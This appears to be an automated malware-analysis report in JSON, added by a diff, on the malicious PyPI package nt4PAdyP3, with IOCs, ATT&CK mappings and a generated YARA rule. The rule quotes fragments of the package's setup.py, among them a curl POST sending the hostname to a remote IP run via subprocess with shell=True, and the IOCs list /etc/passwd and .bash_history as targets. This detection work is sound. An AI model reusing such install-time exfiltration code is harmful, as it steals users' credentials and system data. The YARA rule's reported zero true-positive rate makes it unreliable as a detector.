@@ -1,0 +1,208 @@
+{
+  "package": {
+    "name": "nt4PAdyP3",
+    "version": "0.0.2",
+    "sha256": "3dbf509837d86cd5cb87cd7211664ccd3199a5c2f96bb3a79579c8b35f47558f",
+    "files_count": 14
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Gọi mạng để tải dữ liệu từ https://www.baidu.com",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 9,
+        "snippet": "data = requests.get(\"https://www.baidu.com\")"
+      },
+      "evidence_ids": [
+        "E9"
+      ]
+    },
+    {
+      "description": "Chạy lệnh hệ thống qua shell",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 15,
+        "snippet": "subprocess.run(curl_command, shell=True)"
+      },
+      "evidence_ids": [
+        "E10"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "http://43.139.166.32:8080",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 14
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "ip",
+      "value": "43.139.166.32",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 14
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "path",
+      "value": "/etc/passwd",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 14
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "path",
+      "value": ".bash_history",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 14
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI nt4PAdyP3==0.0.2 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "semgrep_scan: rule cmp198-shell-download-exec tại setup.py:15",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1005",
+      "name": "Data from Local System",
+      "evidence": "static_facts: rule T1005 tại setup.py:14",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "static_facts: rule T1041 tại setup.py:9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "static_facts: rule T1059.004 tại setup.py:14",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại setup.py:9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1552.003",
+      "name": "Unsecured Credentials: Shell History",
+      "evidence": "static_facts: rule T1552.003 tại setup.py:14",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"3dbf509837d86cd5cb87cd7211664ccd3199a5c2f96bb3a79579c8b35f47558f\"\n        package = \"nt4PAdyP3==0.0.2\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"43.139.166.32\" ascii wide nocase\n        $ioc0_b64 = \"43.139.166.32\" base64\n        $code0 = \"data = requests.get(\\\"https://www.baidu.com\\\")\" ascii\n        $near0 = \"data = requests.get(\\\"https://www.baidu.com\\\")\" ascii\n        $near1 = \"print(data.status_code)\" ascii\n        $near2 = \"print(\\\"readver\\\")\" ascii\n        $near3 = \"curl_command = 'curl -X POST -H \\\"Hostname: $(hostname)\\\" -H \\\"pack\" ascii\n        $near4 = \"subprocess.run(curl_command, shell=True)\" ascii\n        $near5 = \"name=\\\"nt4PAdyP3\\\",\" ascii\n        $near6 = \"version=read_ver(),\" ascii\n        $near7 = \"description=read_des(),\" ascii\n        $near8 = \"install_requires=[\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or any of ($code*) or 7 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7317,
+    "seconds": 14.04,
+    "ram_peak_mb": 442.8,
+    "ram_agent_peak_mb": 128.6,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 7,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 1,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-setup-network (other)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 25,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 727
+    },
+    "package_subdir": "2024-06-17-nt4padyp3-v0.0.2/nt4padyp3-0.0.2"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261231_021419_731769_2024-06-17-nt4padyp3-v0.0.2.jsonl"
+}
